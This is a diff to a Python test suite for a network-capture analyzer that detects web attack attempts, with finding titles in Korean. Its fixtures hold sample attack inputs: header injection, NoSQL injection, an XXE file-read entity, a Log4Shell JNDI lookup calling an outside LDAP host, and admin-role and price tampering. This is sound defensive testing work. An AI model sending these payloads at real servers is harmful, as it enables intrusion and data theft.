@@ -36,6 +36,10 @@ def look(request, response=b"", more=()):
     ("HTTP 헤더 주입 시도 의심", ask("/?lang=ko%0d%0aSet-Cookie:%20admin=1"), answer(headers="Set-Cookie: admin=1\r\n"), 0),
     ("HTTP 헤더 주입 시도 의심", ask("/?lang=ko%0aX-A:%201"), answer(), 1),
     ("NoSQL 인젝션 시도 의심", ask("/login?pw[$ne]=1"), b"", 1),
+    ("NoSQL 인젝션 시도 의심", ask('/?body={"pw":{"$ne":""}}'), answer(), 1),
+    ("권한이 쿠키에 그대로 적혀 있음", ask(headers="Cookie: a=1; role=admin\r\n"), answer(), ""),
+    ("권한을 정하는 값을 입력으로 보냄", ask("/me?name=a&is_admin=true"), answer(), 1),
+    ("권한을 정하는 값을 입력으로 보냄", ask("/me?name=a&is_admin=true"), answer("403 No"), 2),
     ("XXE 시도 의심", ask(headers="Content-Type: text/xml\r\nContent-Length: 48\r\n", method="POST",
                        body='<!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/a">]>'), answer(body="root:x:0:0:root"), 0),
     ("다른 사이트에 로그인한 화면을 열어 줌(CORS)", ask(headers="Origin: https://evil.test\r\n"),
@@ -49,6 +53,15 @@ def test_finds(title, request_, reply, verdict):
     assert found[title].verdict == ("" if verdict == "" else words[verdict])
 
 
+def test_changed_price():
+    def buy(item, price, port):
+        return talk_packets(ask(f"/buy?item={item}&price={price}"), answer(), sport=port)
+    title = "같은 상품의 가격이 요청마다 다름"
+    report = analyze(pcap(buy("tv", 900, 40001) + buy("tv", 1, 40002)))
+    assert [f.verdict for f in report.findings if f.title == title] == ["응답만으로는 알 수 없음"]
+    assert title not in str(analyze(pcap(buy("tv", 900, 40001) + buy("pc", 1, 40002) + buy("tv", 900, 40003))).findings)
+
+
 def test_log4shell_that_worked():
     found = look(ask(headers="X-A: ${jndi:ldap://6.6.6.6:1389/a}\r\n"), answer(), [tcp(B, 40000, "6.6.6.6", 1389, 2, 0)])
     assert found["Log4Shell 시도 의심"].verdict == "통했을 가능성 큼"
@@ -56,6 +69,7 @@ def test_log4shell_that_worked():
 
 @pytest.mark.parametrize("request_,reply", [
     (ask("/scan?url=http://t.test/a", "User-Agent: Mozilla/5.0\r\n"), answer(body="Traceback (most recent call last) 설명")),
+    (ask("/?role=editor&log=1", "Cookie: level=3; admin=0123456789abcdef0123\r\n"), answer()),
     (ask("/go?next=/home"), answer("302 Found", "Location: /home\r\n")),
     (ask("/?u=https://example.com/"), answer(headers="Access-Control-Allow-Origin: *\r\n")),
     (ask(headers="Origin: http://t.test\r\n"),
